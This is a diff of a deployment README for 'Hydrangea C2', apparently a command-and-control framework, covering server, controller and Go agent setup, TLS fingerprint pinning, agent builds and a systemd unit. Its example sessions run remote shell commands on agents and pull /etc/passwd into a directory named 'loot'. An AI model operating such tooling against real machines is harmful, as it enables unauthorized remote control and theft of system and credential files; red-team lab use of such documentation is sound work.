@@ -1,142 +1,202 @@
-# Hydrangea C2 — Deploying Server & Controller
+# Hydrangea C2 — Installation & Deployment
 
-## What you’ll need (both setups)
+## Prerequisites
 
-* Python **3.10+** on machines that will run the **server** and/or **controller**.
-* One **auth token** you’ll reuse everywhere (server, controller, clients).
-* Open TCP port(s) on the server (e.g., **9000**, optionally also **9001**).
-* The **Go client** binaries (or build them later).
+| Component | Requirement |
+|---|---|
+| Server & Controller | Python **3.10+**, [Poetry](https://python-poetry.org/) |
+| Go agent (manual build) | Go **1.23+** |
+| Go agent (cross-compile) | [Nix](https://nixos.org/) |
+| TLS auto-cert | `openssl` in `PATH` |
 
-> Hydrangea’s server listens on one or more ports and accepts **both** controller (admin) connections and client connections on those same ports.
+### Install Python dependencies
+
+Run once from the project root after cloning:
+
+```bash
+poetry install
+```
+
+This creates an isolated virtualenv and installs `rich`, `prompt_toolkit`, and the dev linter `ruff`.
 
 ---
 
-## 1) Server and Controller on **Different** Machines
+## 1) Server and Controller on Different Machines
 
 ### 1.1 Start the server on Host A
 
-Pick your listening ports, storage path, and token.
-
 ```bash
-# On Host A (the server box)
-python server.py --host 0.0.0.0 --ports 9000 9001 \
+# Plain TCP, single port
+poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
   --storage ./server_storage \
   --auth-token supersecret
+
+# Multiple ports
+poetry run hydrangea-server --host 0.0.0.0 --ports 9000 9001 \
+  --storage ./server_storage \
+  --auth-token supersecret
+
+# With TLS — auto-generates a self-signed cert via openssl
+poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
+  --auth-token supersecret --tls-auto
+
+# With TLS — bring your own cert/key
+poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
+  --auth-token supersecret --tls-cert server.crt --tls-key server.key
 ```
+
+When TLS is enabled the server prints a SHA-256 fingerprint at startup — copy it for use with the controller and agents.
 
 **Notes**
+- `--host 0.0.0.0` binds to all interfaces so both controller and clients can reach it.
+- Files pulled from clients land under `server_storage/<client_id>/` unless you pass an absolute `--dest`.
+- Both controller and client connections are accepted on the same port(s).
 
-* `--host 0.0.0.0` binds to all interfaces (so your controller and clients can reach it).
-* Files sent **from** clients via `pull` land under `./server_storage/<client_id>/` unless you specify an absolute `--dest`.
-* You can run multiple ports; both controller and clients may use any one of them.
-
-### 1.2 Use the controller from Host B (your operator workstation)
-
-Point the controller at Host A and one of its ports.
+### 1.2 Start the controller on Host B
 
 ```bash
-# On Host B (the controller box)
-# List connected clients (should be empty until you connect one)
-python serverctl.py --host <SERVER_IP_OR_DNS> --port 9000 --auth-token supersecret
+# Plain TCP
+poetry run hydrangea-ctl --host <SERVER_IP> --port 9000 --auth-token supersecret
 
-# When clients appear, you can run orders
->> exec --client laptop1 --command "uname -a" --shell
+# With TLS + fingerprint pinning (fingerprint from the server startup banner)
+poetry run hydrangea-ctl --host <SERVER_IP> --port 9000 --auth-token supersecret \
+  --tls --tls-fingerprint <hex>
 
->> list --client laptop1 --path /var/log --wait
+# UI flags
+poetry run hydrangea-ctl --host <SERVER_IP> --port 9000 --auth-token supersecret \
+  --no-banner --no-color
 ```
 
-> Replace `<SERVER_IP_OR_DNS>` with Host A’s reachable IP/DNS (e.g., `10.0.0.5`).
+The controller validates connectivity and the auth token before entering the REPL.
+
+Once inside, list connected clients and send orders:
+
+```
+>> clients
+>> use laptop1
+>> list --path /var/log
+>> exec --command "uname -a" --shell
+>> session
+```
+
+> Replace `<SERVER_IP>` with Host A's reachable IP or DNS name (e.g. `10.0.0.5`).
 
 ### 1.3 Connect a client to the server
 
-From any machine where you run the Go (or Python) agent, point it at Host A.
-
 ```bash
-# Example client run (flags may vary by your Go client)
-hydrangea-client-linux-amd64 \
-  --server <SERVER_IP_OR_DNS> \
-  --port 9000 \
-  --auth-token supersecret \
-  --client-id laptop1
+# Plain TCP
+./hydrangea-client --server <SERVER_IP> --port 9000 \
+  --auth-token supersecret --client-id laptop1
+
+# With TLS + fingerprint pinning
+./hydrangea-client --server <SERVER_IP> --port 9000 \
+  --auth-token supersecret --client-id laptop1 \
+  --tls --tls-fingerprint <hex>
 ```
 
-Once connected, the controller on Host B will see `laptop1` in `clients` and can send orders.
+Once connected, `clients` in the REPL will show `laptop1` and you can target it.
 
-**Firewall/NAT checklist**
-
-* Allow inbound TCP **9000/9001** on Host A.
-* From Host B and client hosts, you must be able to reach `<SERVER_IP_OR_DNS>:9000`.
+**Firewall checklist**
+- Allow inbound TCP on the server port(s) (e.g. 9000) on Host A.
+- Both Host B (controller) and client machines must be able to reach `<SERVER_IP>:9000`.
 
 ---
 
-## 2) Server and Controller on the **Same** Machine
+## 2) Server and Controller on the Same Machine
 
-This is handy for local labs or a single jump box.
+Convenient for local labs or a single jump box.
 
 ### 2.1 Start the server
 
 ```bash
-# On the same box you’ll run the controller
-python server.py --host 127.0.0.1 --ports 9000 \
+poetry run hydrangea-server --host 127.0.0.1 --ports 9000 \
   --storage ./server_storage \
   --auth-token supersecret
 ```
 
-> You can still use `0.0.0.0` if remote clients must reach it; for local-only labs `127.0.0.1` is fine.
+Use `--host 0.0.0.0` instead if remote clients also need to reach this server.
 
-### 2.2 Run the controller (talking to localhost)
+### 2.2 Start the controller
 
 ```bash
-python serverctl.py --host 127.0.0.1 --port 9000 --auth-token supersecret clients
+# Connect and open the REPL
+poetry run hydrangea-ctl --port 9000 --auth-token supersecret
+
+# Or let the controller auto-start a server instance for you
+poetry run hydrangea-ctl --port 9000 --auth-token supersecret --start-srv
 ```
+
+`--start-srv` spawns `hydrangea-server` in the background with the same host/port/token, then immediately opens the REPL — useful for single-machine labs.
 
 ### 2.3 Connect a client
 
-* **If the client runs on the same box**, just point to `127.0.0.1:9000`.
-* **If the client runs elsewhere**, point it to the server box IP (and ensure the server bind is reachable, e.g., `--host 0.0.0.0` and firewall allows inbound).
-
 ```bash
 # Same-box client
-hydrangea-client-linux-amd64 \
-  --server 127.0.0.1 \
-  --port 9000 \
-  --auth-token supersecret \
-  --client-id labvm
+./hydrangea-client --server 127.0.0.1 --port 9000 \
+  --auth-token supersecret --client-id labvm
+
+# Remote client pointing at this box
+./hydrangea-client --server <THIS_BOX_IP> --port 9000 \
+  --auth-token supersecret --client-id remote1
 ```
 
 ---
 
-## Quick “first run” script (either setup)
-
-**Server**
+## 3) Quick Full Example (same machine, plain TCP)
 
 ```bash
-python server.py --host 0.0.0.0 --ports 9000 \
-  --storage ./server_storage \
-  --auth-token supersecret
+# Terminal 1 — server
+poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
+  --storage ./loot --auth-token s3cr3t
+
+# Terminal 2 — controller
+poetry run hydrangea-ctl --port 9000 --auth-token s3cr3t
+
+# Terminal 3 — agent (after building it)
+./hydrangea-client --server 127.0.0.1 --port 9000 \
+  --auth-token s3cr3t --client-id testbox
 ```
 
-**Controller**
+Then in the REPL:
 
-```bash
-python serverctl.py --host <SERVER_IP_OR_DNS> --port 9000 --auth-token supersecret clients
 ```
+>> clients
+  testbox
 
-**Client**
-
-```bash
-hydrangea-client-linux-amd64 \
-  --server <SERVER_IP_OR_DNS> \
-  --port 9000 \
-  --auth-token supersecret \
-  --client-id mybox
+>> use testbox
+>> session
+>> list --path /tmp
+>> exec --command "id" --shell
+>> pull --src /etc/passwd --dest passwd.txt
 ```
 
 ---
 
-## Optional: systemd unit for the server
+## 4) Full Example with TLS
 
-Create `/etc/systemd/system/hydrangea-server.service`:
+```bash
+# Terminal 1 — server (generates hydrangea.crt / hydrangea.key on first run)
+poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
+  --auth-token s3cr3t --tls-auto
+# Server prints:  Fingerprint  a1b2c3d4...
+
+# Terminal 2 — controller (pin the fingerprint)
+poetry run hydrangea-ctl --port 9000 --auth-token s3cr3t \
+  --tls --tls-fingerprint a1b2c3d4...
+
+# Build a TLS-pinned agent from the REPL
+>> build-client --server-host 10.0.0.5 --server-port 9000 \
+     --build-auth-token s3cr3t \
+     --build-tls --build-tls-fingerprint a1b2c3d4...
+```
+
+The generated agent connects over TLS and rejects any certificate that doesn't match the pinned fingerprint.
+
+---
+
+## 5) Running the Server as a systemd Service
+
+Create `/etc/systemd/system/hydrangea-server.service`, replacing paths and token:
 
 ```ini
 [Unit]
@@ -147,19 +207,21 @@ Wants=network-online.target
 [Service]
 Type=simple
 WorkingDirectory=/opt/hydrangea
-ExecStart=/usr/bin/python3 server.py --host 0.0.0.0 --ports 9000 9001 --storage ./server_storage --auth-token supersecret
+ExecStart=/opt/hydrangea/.venv/bin/hydrangea-server \
+  --host 0.0.0.0 --ports 9000 \
+  --storage /opt/hydrangea/server_storage \
+  --auth-token supersecret
 Restart=on-failure
 RestartSec=2s
 User=hydrangea
 Group=hydrangea
-Nice=5
 NoNewPrivileges=true
 
 [Install]
 WantedBy=multi-user.target
 ```
 
-Then:
+> The Poetry virtualenv binary is at `.venv/bin/hydrangea-server` when `poetry install` is run with `POETRY_VIRTUALENVS_IN_PROJECT=true`, or find the path with `poetry run which hydrangea-server`.
 
 ```bash
 sudo systemctl daemon-reload
@@ -171,14 +233,10 @@ journalctl -u hydrangea-server -f
 
 ## Troubleshooting
 
-* **`unknown_target` from controller**
-  The client ID isn’t connected (or typo). Run `clients` to see the exact ID.
-
-* **No output / timeouts on `exec` or `list --wait`**
-  Increase `--timeout`; check client reachability and server logs.
-
-* **Pulled file didn’t show up where expected**
-  If `--dest` is **relative**, it’s stored under `server_storage/<client_id>/`. Use an **absolute** path to force an exact server location.
-
-* **Clients can’t connect**
-  Verify server bind (`--host 0.0.0.0` if remote), firewall rules, and that the **auth token** matches exactly.
+* **`unknown_target` from the controller** — the client ID isn't connected (or there's a typo). Run `clients` to see the exact registered ID.
+* **`list` returns no output** — by default `list` waits and renders; if the client is slow, pass `--timeout 30` to extend the wait.
+* **`exec` timeout** — the default is 30 s; pass `--timeout <sec>` for long-running commands.
+* **Pulled file not where expected** — relative `--dest` stores under `server_storage/<client_id>/`; use an absolute path to force an exact server-side location.
+* **Clients can't connect** — verify `--host 0.0.0.0` on the server, firewall rules on the server port, and that the auth token matches exactly on all three components.
+* **TLS fingerprint mismatch** — copy the fingerprint directly from the server startup banner; both `aabbcc…` and `AA:BB:CC:…` formats are accepted.
+* **`openssl` not found** — install `openssl` or provide `--tls-cert`/`--tls-key` instead of `--tls-auto`.
